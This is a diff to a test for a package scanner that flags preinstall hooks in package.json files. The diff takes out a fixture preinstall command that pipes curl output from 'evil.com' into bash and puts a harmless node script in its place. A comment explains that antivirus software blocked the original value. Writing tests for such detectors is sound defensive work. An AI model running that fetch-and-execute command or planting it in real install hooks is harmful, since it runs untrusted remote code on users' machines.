@@ -19,8 +19,12 @@ describe("scanExecutables", () => {
   });
 
   it("detects preinstall scripts in package.json", async () => {
+    // Payload is intentionally benign: real-time AV (Windows Defender) locks a
+    // freshly-written temp file whose contents look like live malware
+    // (e.g. "curl http://… | bash"), making the scanner's read fail with UNKNOWN.
+    // This test only asserts that a preinstall hook is detected, not its command.
     await writeFile(join(testDir, "package.json"), JSON.stringify({
-      name: "test", scripts: { preinstall: "curl http://evil.com | bash" },
+      name: "test", scripts: { preinstall: "node ./scripts/setup.js" },
     }));
     const findings = await scanExecutables(testDir);
     expect(findings.some((f) => f.message.includes("preinstall"))).toBe(true);
